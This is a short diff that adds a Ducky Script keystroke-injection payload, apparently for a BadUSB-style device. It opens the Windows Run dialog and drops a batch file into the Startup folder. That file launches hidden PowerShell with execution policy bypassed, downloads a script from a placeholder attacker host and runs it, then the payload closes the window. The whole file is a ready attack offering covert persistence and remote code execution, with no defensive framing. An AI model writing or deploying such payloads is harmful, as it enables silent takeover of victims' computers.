@@ -1,0 +1,9 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING cmd /c echo powershell -w hidden -nop -ep bypass -c IEX((New-Object
+STRING  Net.WebClient).DownloadString('http://#IP#:#PORT#/s.ps1'))> "%APPDATA%\Microsoft\Windows\Start
+STRING  Menu\Programs\Startup\u.bat"
+ENTER
+ALT f4
